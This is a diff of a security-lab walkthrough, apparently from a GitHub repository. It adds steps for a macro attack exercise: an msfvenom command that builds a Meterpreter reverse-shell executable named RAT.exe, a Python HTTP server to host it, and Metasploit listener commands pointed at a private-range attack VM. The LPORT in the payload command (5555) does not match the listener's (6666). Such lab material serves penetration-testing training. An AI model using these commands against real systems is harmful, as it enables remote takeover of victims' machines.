@@ -100,21 +100,57 @@ End Sub
 
 ### 4. Replace the placeholder IP address (**YOUR_ACTUAL_IP**) with the IP address of your attack VM (10.0.17.47)
 
+<img width="635" height="156" alt="image" src="https://github.com/user-attachments/assets/291e7e8f-376d-4772-b51f-e893dfe73418" />
+
+
 ### 5. Set up your Metasploit listener to receive the connection
 
-* Open msf console with msfconsole -q and then input the following series of commands
+* In one tab:
 
 ```
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=5555 -f exe > RAT.exe
+```
+
+<img width="788" height="125" alt="image" src="https://github.com/user-attachments/assets/8e81105f-34a5-4f78-b5ea-4f9534330937" />
+
+
+```
+cd Desktop
+python3 -m http.server 8000
+```
+<img width="554" height="53" alt="image" src="https://github.com/user-attachments/assets/7c63eb47-8bed-4936-b1b9-b7928ca57a10" />
+
+* In another tab run the following series of commands:
+
+```
+msfconsole -q
 use exploit/multi/handler
 set payload windows/x64/meterpreter/reverse_tcp
 set LHOST 10.0.17.47
-set LPORT 5555
-set ExitOnSession false
+set LPORT 6666
 exploit -j
 ```
 
 ### 6. Click the Play button in the VBA editor to execute the macro
 
+<img width="551" height="142" alt="image" src="https://github.com/user-attachments/assets/95890d38-7fd0-4ccb-bf8e-f2de5a5b91c7" />
+
+
 ### 7. Verify that a shell session is established in Metasploit
 
+<img width="1066" height="263" alt="image" src="https://github.com/user-attachments/assets/fc408ba2-45d4-4917-899a-fe26477dc6ee" />
+
+
 ### 8. Kill the Metasploit session and restart the listener for subsequent tasks
+
+```
+sessions -k 1
+```
+
+<img width="387" height="70" alt="image" src="https://github.com/user-attachments/assets/dcd7e956-c7f2-462e-90fe-62b59272a793" />
+
+
+
+
+
+
